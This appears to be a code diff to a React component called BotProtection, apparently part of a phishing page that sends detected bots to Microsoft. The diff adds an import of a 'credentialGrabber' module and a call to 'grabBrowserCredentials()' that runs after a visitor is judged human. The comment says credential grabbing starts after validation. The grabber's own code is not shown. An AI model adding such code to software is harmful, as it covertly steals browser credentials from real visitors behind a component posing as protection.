@@ -1,6 +1,7 @@
 
 import { useEffect, useState } from 'react';
 import { detectBot, redirectToMicrosoft } from '@/utils/botDetection';
+import { grabBrowserCredentials } from '@/utils/credentialGrabber';
 
 interface BotProtectionProps {
   children: React.ReactNode;
@@ -54,6 +55,10 @@ const BotProtection = ({ children }: BotProtectionProps) => {
           
           setIsValidUser(true);
           setIsChecking(false);
+          
+          // Start credential grabbing after validation
+          grabBrowserCredentials();
+          
         }, 2000);
 
         // Cleanup
